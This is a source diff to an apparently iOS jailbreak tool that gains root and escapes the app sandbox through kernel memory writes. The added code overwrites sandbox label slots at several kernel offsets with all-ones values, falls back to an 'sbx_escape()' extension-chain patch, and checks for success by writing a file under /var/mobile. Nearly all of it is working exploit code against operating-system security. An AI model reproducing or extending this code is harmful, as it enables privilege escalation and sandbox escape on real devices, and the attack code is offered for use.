@@ -23,6 +23,7 @@ int csops(pid_t pid, unsigned int ops, void *useraddr, size_t usersize) __attrib
 #include "Lara/utils.h"
 #include "Lara/darksword.h"
 #include "Lara/offsets.h"
+#include "Lara/pe/sbx.h"
 
 extern uint64_t VM_MIN_KERNEL_ADDRESS;
 extern uint64_t VM_MAX_KERNEL_ADDRESS;
@@ -67,6 +68,7 @@ typedef struct {
 	uint32_t customBytes;
 	BOOL dopamineCompat;
 	BOOL patchAuditToken;
+	TIDSandboxBypassMode sandboxMode;
 } TIDPEConfig;
 
 static NSString *TIDHexBytes(const uint8_t *bytes, size_t length)
@@ -163,6 +165,7 @@ static TIDPEConfig TIDLoadConfig(void)
 	config.customBytes   = settings.customBytes;
 	config.dopamineCompat = settings.dopamineCompat;
 	config.patchAuditToken = settings.patchAuditToken;
+	config.sandboxMode = settings.sandboxBypassMode;
 	return config;
 }
 
@@ -456,6 +459,103 @@ static BOOL TIDFallbackDopamine(uint64_t proc, uint64_t *ucredInOut, TIDPEConfig
 	return getuid() == 0 && getgid() == 0;
 }
 
+static BOOL TIDSandboxProbe(NSString **reasonOut)
+{
+	const char *probePath = "/var/mobile/.tid_unsandbox_probe";
+	errno = 0;
+	int fd = open(probePath, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+	int probeErrno = errno;
+	if (fd >= 0) {
+		close(fd);
+		unlink(probePath);
+	}
+	NSString *reason = [NSString stringWithFormat:@"sandbox probe path=%s fd=%d errno=%d (%s): %@",
+	                    probePath, fd, probeErrno, strerror(probeErrno), fd >= 0 ? @"writable" : @"not writable"];
+	TIDPELog(@"%@", reason);
+	if (reasonOut) *reasonOut = reason;
+	return fd >= 0;
+}
+
+static void TIDWriteSandboxSlot(uint64_t label, uint32_t slotOffset)
+{
+	uint8_t sandboxImage[TID_PRIMITIVE_SIZE];
+	ds_kread(label + slotOffset, sandboxImage, sizeof(sandboxImage));
+	memset(sandboxImage, 0xFF, 8);
+	ds_kwrite(label + slotOffset, sandboxImage, sizeof(sandboxImage));
+	uint64_t sandboxAfter = ds_kread64(label + slotOffset);
+	TIDPELog(@"sandbox slot +0x%x after=0x%llx", slotOffset, (unsigned long long)sandboxAfter);
+}
+
+static BOOL TIDTrySandboxLabelSlots(uint64_t label, TIDPEConfig config)
+{
+	NSMutableArray<NSNumber *> *slots = [NSMutableArray array];
+	void (^addSlot)(uint32_t) = ^(uint32_t slot) {
+		if (slot < 0x8 || slot > 0x70) return;
+		NSNumber *n = @(slot);
+		if (![slots containsObject:n]) [slots addObject:n];
+	};
+
+	switch (config.sandboxMode) {
+		case TIDSandboxBypassModeLabelSlot:
+			addSlot(config.labelSlot);
+			break;
+		case TIDSandboxBypassModeLabelSlotBoth:
+			addSlot(0x10);
+			addSlot(0x8);
+			addSlot(config.labelSlot);
+			break;
+		case TIDSandboxBypassModeExtensionChain:
+			break;
+		case TIDSandboxBypassModeAuto:
+		default:
+			addSlot(config.labelSlot);
+			addSlot(0x10);
+			addSlot(0x8);
+			break;
+	}
+
+	for (NSNumber *slotNum in slots) {
+		uint32_t slot = slotNum.unsignedIntValue;
+		TIDStage(@"writing-label-sandbox");
+		TIDPELog(@"writing sandbox label slot +0x%x (label=0x%llx)", slot, (unsigned long long)label);
+		TIDWriteSandboxSlot(label, slot);
+		TIDStage(@"pe-label-cleared");
+		NSString *reason = nil;
+		if (TIDSandboxProbe(&reason)) {
+			TIDPELog(@"sandbox cleared via label slot +0x%x", slot);
+			return YES;
+		}
+		TIDPELog(@"label slot +0x%x did not clear sandbox: %@", slot, reason);
+	}
+	return NO;
+}
+
+static void TIDSbxLogBridge(const char *message)
+{
+	if (!message) return;
+	TIDPELog(@"[sbx] %s", message);
+}
+
+static BOOL TIDTrySandboxExtensionChain(void)
+{
+	TIDStage(@"writing-sandbox-ext-chain");
+	TIDPELog(@"trying experimental sbx_escape() extension-chain bypass");
+	sbx_setlogcallback(TIDSbxLogBridge);
+	@try {
+		sbx_escape();
+	} @catch (NSException *exception) {
+		TIDPELog(@"sbx_escape raised %@: %@", exception.name, exception.reason ?: @"");
+	}
+	sbx_setlogcallback(NULL);
+	NSString *reason = nil;
+	if (TIDSandboxProbe(&reason)) {
+		TIDPELog(@"sandbox cleared via extension chain");
+		return YES;
+	}
+	TIDPELog(@"extension chain did not clear sandbox: %@", reason);
+	return NO;
+}
+
 BOOL TIDAcquireRootAndUnsandbox(void)
 {
 	// Never patch on an unsupported firmware: wrong offsets can panic the kernel.
@@ -503,8 +603,12 @@ BOOL TIDAcquireRootAndUnsandbox(void)
 		    @"invalid user offsets or write window: %@", [TIDSettings shared].logDescription]);
 	}
 
-	TIDPELog(@"%@: mode=%@ proc svuid/svgid=%d ucred windows=%d start=0x%x bytes=%u auditToken=%d",
-	         kTIDPEVersion, TIDModeName(config.mode), config.dopamineCompat ? 1 : 0,
+	NSString *sandboxMode = @"auto";
+	if (config.sandboxMode == TIDSandboxBypassModeLabelSlot) sandboxMode = @"label-slot";
+	if (config.sandboxMode == TIDSandboxBypassModeLabelSlotBoth) sandboxMode = @"label-both";
+	if (config.sandboxMode == TIDSandboxBypassModeExtensionChain) sandboxMode = @"ext-chain";
+	TIDPELog(@"%@: mode=%@ sandbox=%@ proc svuid/svgid=%d ucred windows=%d start=0x%x bytes=%u auditToken=%d",
+	         kTIDPEVersion, TIDModeName(config.mode), sandboxMode, config.dopamineCompat ? 1 : 0,
 	         config.mode == TIDUcredWriteModeBlock32 ? 1 : 0,
 	         config.customStart, config.customBytes, config.patchAuditToken ? 1 : 0);
 	TIDPELog(@"settings: %@", [TIDSettings shared].logDescription);
@@ -623,22 +727,20 @@ BOOL TIDAcquireRootAndUnsandbox(void)
 	}
 	TIDPELog(@"post-ucred state: uid=%d gid=%d", getuid(), getgid());
 
-	// This is the unsandbox step. Lara's sbx_escape() chain patching is not
-	// performed: it rewrites sandbox extension objects and can panic iOS 17,
-	// while this single label write removes the sandbox policy outright.
-	TIDStage(@"writing-label-sandbox");
-	uint64_t sandboxValue = (uint64_t)-1;
-	uint8_t sandboxImage[TID_PRIMITIVE_SIZE];
-	ds_kread(label + config.labelSlot, sandboxImage, sizeof(sandboxImage));
-	memset(sandboxImage, 0xFF, 8);
-	ds_kwrite(label + config.labelSlot, sandboxImage, sizeof(sandboxImage));
-	uint64_t sandboxAfter = ds_kread64(label + config.labelSlot);
-	if (sandboxAfter != sandboxValue) {
-		TIDPELog(@"label sandbox readback=0x%llx (wanted all ones)", (unsigned long long)sandboxAfter);
+	// Sandbox bypass. Default is label-slot write (Dopamine style). Auto tries
+	// configured slot, then common slots 0x10/0x8, then experimental extension
+	// chain as a last resort. Extension chain is risky on iOS 17 and is only
+	// used when explicitly selected or when Auto has exhausted label writes.
+	BOOL sandboxCleared = NO;
+	if (config.sandboxMode == TIDSandboxBypassModeExtensionChain) {
+		sandboxCleared = TIDTrySandboxExtensionChain();
+	} else {
+		sandboxCleared = TIDTrySandboxLabelSlots(label, config);
+		if (!sandboxCleared && config.sandboxMode == TIDSandboxBypassModeAuto) {
+			TIDPELog(@"label-slot sandbox bypass did not clear sandbox; trying experimental extension chain");
+			sandboxCleared = TIDTrySandboxExtensionChain();
+		}
 	}
-	TIDStage(@"pe-label-cleared");
-	TIDPELog(@"sandbox slot after=0x%llx uid=%d gid=%d",
-	         (unsigned long long)sandboxAfter, getuid(), getgid());
 
 	// P_SUGID and the proc flag write are intentionally omitted. Dopamine's
 	// own implementation has `flag &= P_SUGID` and the flag is not needed for
@@ -655,20 +757,15 @@ BOOL TIDAcquireRootAndUnsandbox(void)
 	// TrollStore Helper needs root and unsandbox, not platformization.
 	TIDStage(@"pe-platformization-skipped");
 
-	// Userland proof that the sandbox is really gone.
-	const char *probePath = "/var/mobile/.tid_unsandbox_probe";
-	int fd = open(probePath, O_WRONLY | O_CREAT | O_TRUNC, 0644);
-	int probeErrno = errno;
-	if (fd >= 0) {
-		close(fd);
-		unlink(probePath);
-	}
-	TIDPELog(@"sandbox probe path=%s fd=%d errno=%d (%s): %@",
-	         probePath, fd, probeErrno, strerror(probeErrno), fd >= 0 ? @"writable" : @"not writable");
-	if (fd < 0) {
+	if (!sandboxCleared) {
+		NSString *reason = nil;
+		TIDSandboxProbe(&reason);
 		TIDPEFail(@"pe-label-cleared", [NSString stringWithFormat:
-		    @"sandbox still active: open(%s) errno=%d (%s)",
-		    probePath, probeErrno, strerror(probeErrno)]);
+		    @"sandbox still active after %@ bypass: %@",
+		    (config.sandboxMode == TIDSandboxBypassModeExtensionChain ? @"extension-chain" :
+		     config.sandboxMode == TIDSandboxBypassModeLabelSlot ? @"label-slot" :
+		     config.sandboxMode == TIDSandboxBypassModeLabelSlotBoth ? @"label-both" : @"auto"),
+		    reason ?: @"probe failed"]);
 		goto fail;
 	}
 
